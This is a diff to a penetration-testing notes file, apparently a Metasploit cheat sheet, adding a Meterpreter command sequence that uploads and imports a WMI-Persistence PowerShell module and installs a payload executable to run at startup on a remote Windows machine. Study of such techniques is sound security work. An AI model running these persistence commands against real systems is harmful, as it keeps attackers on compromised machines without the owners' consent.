@@ -568,7 +568,19 @@ https://www.hackingarticles.in/metasploit-for-pentester-migrate/
 
 Wmi
 
-`upload Wmi-Persistence-master`
+`upload Wmi-Persistence-master [Directory on the remote machine]` 
+
+`load powershell`
+
+`powershell_shell`
+
+`cd [Directory on the remote machine]`
+
+`Import-Module ./WMI-Persistence.ps1`
+
+`Install-Persistence -Trigger Startup -Payload "C:\Users\Administrator\Downloads\wmi.exe"`
+
+
 
 
 
